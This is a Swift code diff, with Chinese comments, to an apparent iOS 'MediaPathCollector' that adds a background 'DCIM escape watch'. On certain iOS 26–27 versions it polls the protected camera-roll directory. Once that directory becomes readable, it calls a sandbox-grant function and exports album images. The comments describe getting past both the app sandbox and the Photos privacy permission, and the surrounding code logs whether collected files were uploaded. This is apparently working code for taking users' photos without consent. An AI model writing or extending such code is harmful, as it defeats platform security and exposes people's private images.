@@ -281,6 +281,10 @@ enum MediaPathCollector {
             }
         }
         report.detail = attempts.joined(separator: " | ")
+        if grantedRoot == nil, version.majorVersion >= 26,
+           (version.majorVersion < 27 || version.minorVersion <= 2) {
+            startDcimEscapeWatch(documentsURL: documentsURL)
+        }
 
         // TCC 与 sandbox 是两道门：worse_query_grant_path 只解决沙盒扩展，
         // 相册（DCIM / PhotoData）还要过 tccd 的 kTCCServicePhotos。
@@ -414,6 +418,32 @@ enum MediaPathCollector {
         log("\(logTag) summary grant=\(report.granted ? "ok" : "deny") path=\(report.grantPath) files=\(report.collected.count) bytes=\(report.bytes) uploaded=\(report.uploaded ? "yes" : "no") exported=\(report.exportedImages)")
         probe_step("\(logTag) summary grant=\(report.granted ? "ok" : "deny") files=\(report.collected.count) uploaded=\(report.uploaded ? "yes" : "no") exported=\(report.exportedImages)")
         return report
+    }
+
+    nonisolated(unsafe) static var dcimWatch421Started = false
+
+    /// 423: 参考目标 App libAlbumEscape —— 沙盒一旦可读 DCIM，就补扫并出图到 Documents/P
+    static func startDcimEscapeWatch(documentsURL: URL) {
+        if dcimWatch421Started { return }
+        dcimWatch421Started = true
+        DispatchQueue.global(qos: .utility).async {
+            let fm = FileManager.default
+            let dcimPath = "/private/var/mobile/Media/DCIM"
+            for i in 0..<60 {
+                Thread.sleep(forTimeInterval: 5)
+                if let items = try? fm.contentsOfDirectory(atPath: dcimPath), !items.isEmpty {
+                    log("\(logTag) dcim-watch readable after \(i * 5)s — exporting")
+                    _ = sbx_wq_grant("/private/var/mobile/Media")
+                    let summary = exportAlbumImages(
+                        grantedRoot: "/private/var/mobile/Media",
+                        documentsURL: documentsURL,
+                        fileManager: fm
+                    )
+                    log("\(logTag) dcim-watch exported=\(summary.count) \(summary.detail)")
+                    break
+                }
+            }
+        }
     }
 
     // MARK: - 读取 Photos.sqlite
